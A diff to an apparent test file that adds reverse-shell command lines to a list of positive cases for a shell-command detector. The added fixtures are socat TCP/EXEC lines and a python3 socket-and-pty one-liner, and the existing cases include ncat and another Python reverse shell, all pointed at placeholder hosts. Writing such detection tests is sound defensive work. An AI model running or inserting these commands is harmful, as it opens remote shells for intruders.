@@ -41,9 +41,18 @@ POSITIVE_CASES: list[tuple[str, str]] = [
     ('ncat -c /bin/sh 10.0.0.1 4444', 'nc_reverse_shell'),
     # socat exec:sh|bash
     ('socat exec:sh|bash', 'socat_reverse_shell'),
+    # socat TCP:host:port EXEC:/bin/sh
+    ('socat TCP:host:4444 EXEC:/bin/sh', 'socat_reverse_shell'),
+    # socat TCP4 with pty options and quoted shell
+    ('socat TCP4:10.0.0.1:4444 EXEC:"/bin/bash -li",pty,stderr,setsid,sigint,sane', 'socat_reverse_shell'),
     # Python socket+subprocess+os reverse shell one-liner
     (
         'python -c \'import socket,subprocess,os;s=socket.socket();s.connect(("10.0.0.1",4444));os.dup2(s,0);os.dup2(s,1);os.dup2(s,2);p=subprocess.call(["/bin/bash","-i"])\'',
+        'python_reverse_shell',
+    ),
+    # Python3 socket + os.dup2 + pty.spawn("sh")
+    (
+        'python3 -c \'import socket,os,pty;s=socket.socket();s.connect(("10.0.0.1",4444));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn("sh")\'',
         'python_reverse_shell',
     ),
     # Perl reverse shell
